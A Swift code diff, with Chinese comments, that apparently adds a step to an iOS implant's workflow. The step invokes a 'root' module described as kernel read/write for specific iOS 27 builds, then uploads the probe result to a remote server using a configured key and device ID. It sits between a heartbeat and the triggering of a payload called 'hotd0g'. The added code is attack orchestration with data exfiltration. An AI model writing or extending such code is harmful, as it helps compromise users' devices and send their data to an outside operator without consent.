@@ -222,6 +222,18 @@ enum HZFlow {
             log("心跳失败：\(herr)（继续尝试采集上传）")
         }
 
+        // 1.5) Root 模块：Terminus ANE 内核读写（仅 iOS 27.0–27.2.1 的 exact build）
+        let rootReport = HZRoot.attempt(log: log)
+        let rdata = rootReport.data(using: .utf8) ?? Data()
+        let rst = Int(Date().timeIntervalSince1970)
+        let rname = "root_probe_\(rst).txt"
+        if let rerr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid,
+                                         fileName: rname, kind: "file", count: 1, data: rdata) {
+            log("root_probe 上传失败: \(rerr)")
+        } else {
+            log("root_probe 已上传 \(rname)")
+        }
+
         // 2) 触发 hotd0g（使用本地 Documents 载体，不依赖 iCloud Drive）
         let conn = (hd_connect() as? [String: Any]) ?? [:]
         log("hd_connect ok=\(conn["ok"] ?? "?")")
